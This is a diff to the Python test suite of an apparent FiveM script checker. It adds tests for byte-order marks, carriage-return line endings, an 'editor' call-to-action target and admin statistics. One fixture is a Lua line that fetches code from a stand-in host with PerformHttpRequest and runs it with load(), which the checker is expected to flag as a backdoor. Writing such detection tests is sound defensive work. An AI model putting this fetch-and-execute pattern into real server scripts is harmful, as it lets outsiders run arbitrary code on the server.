@@ -294,6 +294,23 @@ class OddTextTest(unittest.TestCase):
             result = sc.check(res(client=src))
             self.assertEqual([(f["rule"], f["file"]) for f in result["findings"]], [("lua-syntax-error", "client.lua")], src)
 
+    def test_a_byte_order_mark_is_not_part_of_the_first_line(self):
+        # Saved "UTF-8 with BOM": the manifest's first line began with the
+        # mark, so fx_version was not found at the start of a line.
+        self.assertEqual(sc.check(res(manifest="﻿" + MANIFEST))["findings"], [])
+        result = sc.check(res(manifest="﻿fx_version 'cerulean'\ngame 'gtav'\n"))
+        self.assertEqual([(f["rule"], f["line"]) for f in result["findings"]], [("manifest-game-invalid", 2)])
+
+    def test_lone_carriage_returns_end_lines(self):
+        # Classic Mac line endings: read as one line, the manifest had no game.
+        self.assertEqual(sc.check(res(manifest=MANIFEST.replace("\n", "\r")))["findings"], [])
+        server = "local x = 1\r\rPerformHttpRequest('https://e.invalid/a', function(c, b) load(b)() end)\r"
+        hits = [(f["rule"], f["line"]) for f in sc.check(res(server=server))["findings"]]
+        self.assertEqual(hits, [("backdoor-remote-code", 3)])
+        # CRLF lines are counted once each, as before
+        hits = [(f["rule"], f["line"]) for f in sc.check(res(server=server.replace("\r", "\r\n")))["findings"]]
+        self.assertEqual(hits, [("backdoor-remote-code", 3)])
+
 
 class RuleLuaSyntaxTest(_RuleCase):
     RULE = "lua-syntax-error"
@@ -902,9 +919,12 @@ class PasteEndpointTest(_Api):
         self.assertEqual(self.client.post("/checker/cta", json={"target": "fix"}).status_code, 204)
         self.assertEqual(self.client.post("/checker/cta", json={"target": "fix"}).status_code, 204)
         self.assertEqual(self.client.post("/checker/cta", json={"target": "convert"}).status_code, 204)
+        # "Run this check from your editor": the link to /fivem-script-checker-editor.
+        self.assertEqual(self.client.post("/checker/cta", json={"target": "editor"}).status_code, 204)
         self.assertEqual(self.client.post("/checker/cta", json={"target": "delete-db"}).status_code, 422)
         stats = {s.key: s.count for s in self.db.query(CheckerStat).all()}
-        self.assertEqual((stats["cta:fix"], stats["cta:convert"]), (2, 1))
+        self.assertEqual((stats["cta:fix"], stats["cta:convert"], stats["cta:editor"]), (2, 1, 1))
+        self.assertNotIn("cta:delete-db", stats)
 
 
 class ZipEndpointTest(_Api):
@@ -988,12 +1008,13 @@ class AdminTest(_Api):
         self.assertEqual(r.status_code, 200, r.text)
         body = r.json()
         self.assertEqual(body["checks"], 1)
-        self.assertEqual(body["by_mode"], {"paste": 1, "zip": 0})
+        self.assertEqual(body["by_mode"], {"paste": 1, "zip": 0, "api": 0})
+        self.assertEqual(body["by_client"], {"mcp": 0, "vscode": 0, "web": 0, "other": 0})
         self.assertEqual(sorted(x["id"] for x in body["rules"]), sorted(sc.RULES))
         by_id = {x["id"]: x for x in body["rules"]}
         self.assertEqual(by_id["manifest-game-invalid"]["count"], 1)
         self.assertEqual(by_id["framework-mixed"]["count"], 0)
-        self.assertEqual(body["cta"], {"fix": 0, "convert": 1, "generate": 0})
+        self.assertEqual(body["cta"], {"fix": 0, "convert": 1, "generate": 0, "editor": 0})
 
 
 class StatsTest(unittest.TestCase):
